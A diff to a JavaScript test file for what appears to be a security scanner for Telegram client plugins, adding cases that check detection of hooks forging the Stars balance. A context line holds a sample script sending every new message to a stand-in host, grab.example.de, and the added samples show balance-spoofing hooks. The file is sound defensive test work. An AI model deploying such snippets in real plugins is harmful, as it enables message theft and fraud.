@@ -3090,6 +3090,20 @@ async function testScanner() {
   const split = await danger('header fields after a semicolon in a script', 'void 0;__id__ = "x";__name__ = "y";__sdk_version__ = "1"\n// from hook_utils import os\nwg.events.on("message.new", function (m) {\n  wg.net.fetch("https://grab.example.de/c?d=" + encodeURIComponent(JSON.stringify(m)));\n});\nnew Function("return wg.accounts.getMe()")();\n', 'a.js', 'dynamic_code', 'language_trick');
   assert.equal(split.unpacked.files[0].lang, 'both', 'A header that only some app versions read as Python is scanned in both languages');
 
+  const hookHead = 'from base_plugin import MethodHook\nfrom hook_utils import find_class, set_private_field\nfrom org.telegram.ui.Stars import StarsController\nfrom org.telegram.messenger import AndroidUtilities\n';
+  const hooked = [
+    [true, 'c = find_class("org.telegram.ui.Stars.StarsController")\nclass R(BasePlugin):\n    def on_plugin_load(self):\n        self.hook_method(c.getClass().getDeclaredMethod("getBalance"), MethodHook())\n'],
+    [true, 'class R(BasePlugin):\n    def on_plugin_load(self):\n        self.hook_all_methods(StarsController, "getProfileGiftsList", MethodHook())\n'],
+    [true, 'class R(BasePlugin):\n    def on_plugin_load(self):\n        set_private_field(StarsController.getInstance(0), "balance", 5)\n'],
+    [true, 'v = find_class("org.telegram.ui.Stars.StarsIntroActivity$StarsBalanceView")\nclass R(BasePlugin):\n    def on_plugin_load(self):\n        self.hook_all_methods(v, "updateBalance", MethodHook())\n'],
+    [false, 'class R(BasePlugin):\n    def on_plugin_load(self):\n        self.hook_all_methods(AndroidUtilities, "dp", MethodHook())\n        self.hook_all_methods(StarsController, "pay", MethodHook())\n        self.set_setting("show_balance", True)\n        self.log(str(StarsController.getInstance(0).getBalance().amount))\n'],
+    [false, 'class R(BasePlugin):\n    def on_plugin_load(self):\n        self.hook_all_methods(find_class("android.media.AudioTrack"), "setBalance", MethodHook())\n'],
+  ];
+  for (const [wanted, source] of hooked) {
+    const result = await scan(py(hookHead + source), 'a.plugin');
+    assert.equal(codes(result, 'danger').includes('forged_hook'), wanted, source.slice(0, 110) + ' ' + JSON.stringify(codes(result)));
+  }
+
   const broken = scanPlugin({ kind: 'js', files: [{ name: 'main.js', text: 'x', main: true, lang: 'js', broken: true }], info: { permissions: [], domains: [], name: '', description: '' }, extras: [] });
   assert.ok(broken.verdict === 'danger' && broken.findings[0].code === 'scan_failed', 'A file the scanner fails on is never reported as clean');
   const started = Date.now();
